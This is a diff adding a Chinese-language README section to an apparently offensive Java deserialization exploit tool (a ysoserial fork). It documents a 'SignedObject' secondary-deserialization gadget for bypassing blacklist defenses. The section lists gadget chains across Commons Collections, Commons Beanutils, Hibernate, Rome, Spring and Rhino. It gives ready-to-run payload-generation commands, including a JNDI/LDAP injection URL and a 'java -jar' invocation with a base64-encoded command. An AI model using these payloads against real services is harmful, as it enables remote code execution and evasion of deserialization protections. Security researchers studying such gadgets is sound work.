@@ -280,3 +280,33 @@ ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/[base64_encoded_all:
 与之前的扩展类似，这里也不放截图了。
 
 对于 BeanShell1，还通过 ScriptEngineManager 执行 JS 的方式支持回显或内存马的打入。使用方式同上：`EX-`
+
+# SignedObject 二次反序列化 Gadget
+
+用来进行某些场景的绕过（常见如 TemplatesImpl 黑名单，CTF 中常出现的 CC 无数组加黑名单等）
+
+利用链需要调用 SignedObject 的 getObject 方法，因此需要可以调用任意方法、或调用指定类 getter 方法的触发点；
+
+大概包含如下几种可用的常见调用链：
+
+1. InvokerTransformer 调用任意方法（依赖 CC）
+2. BeanComparator 调用 getter 方法（依赖 CB）
+3. BasicPropertyAccessor$BasicGetter 调用 getter 方法(依赖 Hibernate)
+4. ToStringBean 调用全部 getter 方法（依赖 Rome）
+5. MethodInvokeTypeProvider 反射调用任意方法（依赖 spring-core）
+6. MemberBox 反射调用任意方法（依赖 rhino）
+
+* `cc`,`cc4`,`cb`,`hibernate`,`rome`,`rhino`,`spring`
+
+* 利用方式：
+* SignedObjectPayload -> 'CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000' 最后两个参数是反序列化的类型
+
++ JNDI-Injection-Exploit 用法：
+```
+ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:commonscollections6:[base64_encoded_cmd]:1::10000)
+```
+
++ ysoserial
+```
+java -jar JYso-[version].jar -y -g [Gadget] -p "CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000" 
+```
